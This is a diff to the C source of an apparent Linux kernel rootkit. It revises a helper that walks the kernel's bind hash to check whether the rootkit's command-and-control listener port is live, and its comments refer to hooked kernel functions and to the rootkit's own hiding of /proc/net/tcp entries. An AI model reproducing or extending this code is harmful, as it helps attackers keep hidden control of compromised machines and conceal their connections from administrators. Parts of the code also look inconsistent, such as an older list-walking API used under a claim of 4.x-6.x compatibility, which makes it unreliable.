@@ -449,29 +449,36 @@ static notrace int hooked_ctnetlink_dump_table(struct sk_buff *skb,
 static asmlinkage long (*orig_inet_bind)(const struct pt_regs *);
 
 /* v8.4 (unhide fix): is any TCP socket actually bound to @port?
- * Walks the kernel's listening hash directly — immune to our own
- * /proc/net/tcp hiding. inet_hashinfo is not exported on all kernels,
- * so resolve it via kallsyms at first use. Returns true only when a
- * real socket holds the port (i.e. our C2 listener is live). */
+ * Walks the kernel's bind hash (bhash — keyed by local port, stable
+ * struct across 4.x-6.x) directly, immune to our own /proc/net/tcp
+ * hiding. inet_hashinfo is not exported; resolve via kallsyms.
+ * Returns true only when a real socket holds the port (C2 live). */
 static struct inet_hashinfo *nch_inet_hashinfo;
 
 static notrace bool nch_port_in_use(unsigned short port)
 {
-    struct sock *sk;
+    struct inet_bind_bucket *tb;
+    struct hlist_node *node;
     int i;
 
     if (!nch_inet_hashinfo)
         nch_inet_hashinfo = (struct inet_hashinfo *)
             resolve_sym("inet_hashinfo");
-    if (!nch_inet_hashinfo)
+    if (!nch_inet_hashinfo || !nch_inet_hashinfo->bhash)
         return false; /* can't verify — don't block */
 
-    for (i = 0; i < INET_LHTABLE_SIZE; i++) {
-        struct hlist_head *head = &nch_inet_hashinfo->listening_hash[i].head;
-        sk_for_each(sk, head) {
-            if (ntohs(inet_sk(sk)->inet_sport) == port)
+    /* bhash is keyed by local port num; INET_BIND_HASH_SIZE or
+     * bhash_size depending on kernel — walk all buckets. */
+    for (i = 0; i < (int)nch_inet_hashinfo->bhash_size; i++) {
+        spin_lock_bh(&nch_inet_hashinfo->bhash[i].lock);
+        hlist_for_each_entry(tb, node,
+                             &nch_inet_hashinfo->bhash[i].chain) {
+            if (tb->port == port) {
+                spin_unlock_bh(&nch_inet_hashinfo->bhash[i].lock);
                 return true;
+            }
         }
+        spin_unlock_bh(&nch_inet_hashinfo->bhash[i].lock);
     }
     return false;
 }
